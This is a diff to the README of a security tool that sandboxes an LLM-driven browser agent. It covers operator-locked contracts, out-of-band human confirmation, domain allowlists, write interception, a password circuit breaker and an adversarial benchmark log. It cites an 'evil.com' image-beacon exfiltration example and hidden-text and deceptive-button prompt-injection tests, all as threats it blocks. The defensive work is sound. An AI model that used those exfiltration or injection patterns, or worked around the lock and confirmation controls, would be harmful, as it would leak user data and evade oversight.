@@ -31,12 +31,16 @@ npx skills add haoranyoung09-sys/passguard-web-agent
 ```
 
 ### Option B: As an MCP Server (Claude Desktop / Cursor / Antigravity)
-Add this to your MCP config (`mcpServers`):
+Add this to your MCP config (`mcpServers`). Pass `--lock-contract` (**Operator-Locked Mode**) so the LLM cannot widen domains, disable write confirmation, or override read-only bounds:
 ```json
 {
   "passguard-web-agent": {
     "command": "python",
-    "args": ["/path/to/passguard-web-agent/scripts/mcp_server.py"]
+    "args": [
+      "/path/to/passguard-web-agent/scripts/mcp_server.py",
+      "--lock-contract",
+      "/path/to/passguard-web-agent/contracts/readonly-research.yaml"
+    ]
   }
 }
 ```
@@ -48,16 +52,16 @@ Add this to your MCP config (`mcpServers`):
 1. **Dedicated Single-Thread Playwright Actor (`scripts/safe_browser.py`)**
    - All Playwright operations execute serially inside one dedicated worker thread via a task queue, preventing greenlet cross-thread failures behind `ThreadingHTTPServer`.
 2. **Out-of-Band (OOB) Human Confirmation (`scripts/oob_confirm.py`)**
-   - There is **no** `--confirm-risk` CLI flag. High-risk clicks, write requests, and cross-domain data transfers trigger a native always-on-top OS dialog (`tkinter`) outside both the browser DOM and the LLM CLI channel. Fails closed (denies) on headless systems without a display.
-3. **Full-Resource Allowlist & Service Worker Blocking**
+   - There is **no** `--confirm-risk` CLI flag. High-risk clicks, write requests, and cross-domain data transfers spawn an isolated native OS dialog subprocess (`tkinter` on the OS main thread—safe across Windows, macOS, and Linux) with newline/control-char sanitization to prevent webpage label spoofing. Fails closed (denies) on headless systems without a display.
+3. **Full-Resource Allowlist, Strict Narrowing & Service Worker Blocking**
    - Launches Chromium with `service_workers="block"`.
-   - Enforces `--allow-domains` across **all** resource types (documents, XHR/fetch, images, scripts, `ping`/`sendBeacon`, and WebSockets), closing `<img src="evil.com/?d=...">` and beacon exfiltration channels.
+   - Enforces `--allow-domains` across **all** resource types (documents, XHR/fetch, images, scripts, `ping`/`sendBeacon`, and WebSockets), closing `<img src="evil.com/?d=...">` and beacon exfiltration channels. CLI flags can only **narrow** an active contract, never widen domains, TTL, or write confirmation.
 4. **Effect-Based Write Interception + Smart Mode**
    - Intercepts `POST`, `PUT`, `PATCH`, `DELETE`, `ping`, and WebSocket requests in `_route_guard`, summarizing JSON/form fields in human-readable form before approval.
    - Supports `confirm_writes_mode`: `strict` (prompt all writes), `smart` (auto-allow known telemetry paths in `rules.yaml` while still respecting write budgets), or `none`.
-5. **TOCTOU Click Defense & Multi-Frame / Shadow DOM Snapshots**
+5. **TOCTOU Click Defense, Multi-Tab & Open Shadow DOM Support**
    - Invalidates stale refs on navigation and re-reads live element attributes (`innerText`, `aria-label`, `title`, `type`) immediately before clicking.
-   - Scans `page.frames` and open `shadowRoot`s, filtering `display:none`, `visibility:hidden`, low-opacity, `<2px` font, off-screen, and ancestor-same-color hidden text.
+   - Scans `page.frames` and open `shadowRoot`s with Playwright-compatible piercing selectors (making open Shadow DOM elements both visible and clickable), tracks new tabs via `context.on("page")` (`tabs`, `switch-tab`), and provides `back`, `scroll`, `press`, `select`, and `wait`.
 6. **Zero-Credential Password Circuit Breaker**
    - Password fields (`input[type="password"]`, `autocomplete="*password*"`) are stripped from snapshots and blocked in `fill` (verified live in DOM). Login URLs (`path`-boundary matched) and OTP/QR/Passkey pages return exit code `3` (`LOGIN_REQUIRED`) for manual user login.
 7. **Cross-Domain Taint Tracking**
@@ -93,20 +97,23 @@ Add this to your MCP config (`mcpServers`):
 ## Running Tests & Adversarial Bench
 
 ```bash
-# Pure-Python unit tests (13 checks, no browser required)
+# Pure-Python unit tests (15 checks, no browser required)
 python -m unittest discover -s tests -v
 
-# End-to-end adversarial Chromium benchmark (6 checks, requires Playwright + Chromium)
+# End-to-end adversarial Chromium benchmark (9 checks, requires Playwright + Chromium)
 python bench/run_bench.py
 ```
 
-Latest verified `PassGuard Bench` run:
+Latest verified `PassGuard Bench v2` run:
 ```text
-[1/6] Starting BrowserController...
-[2/6] Navigating to adversarial fixture...
-[3/6] Checking hidden-text injection stripping...
-[4/6] Taking snapshot & testing deceptive POST /api/pay...
-[5/6] Testing sendBeacon block & password circuit breaker...
-[6/6] Closing controller & verifying ephemeral cleanup...
-PassGuard Bench: ALL 6 E2E ADVERSARIAL CHECKS PASSED.
+[1/9] Starting BrowserController...
+[2/9] Navigating & checking hidden-text injection stripping...
+[3/9] Taking snapshot & testing deceptive POST /api/pay...
+[4/9] Testing sendBeacon block...
+[5/9] Testing TOCTOU live-DOM mutation defense...
+[6/9] Testing open Shadow DOM piercing click...
+[7/9] Testing select, scroll, press & multi-tab switching...
+[8/9] Testing password-field login circuit breaker...
+[9/9] Closing controller & verifying ephemeral cleanup...
+PassGuard Bench v2: ALL 9 E2E ADVERSARIAL & INTERACTION CHECKS PASSED.
 ```
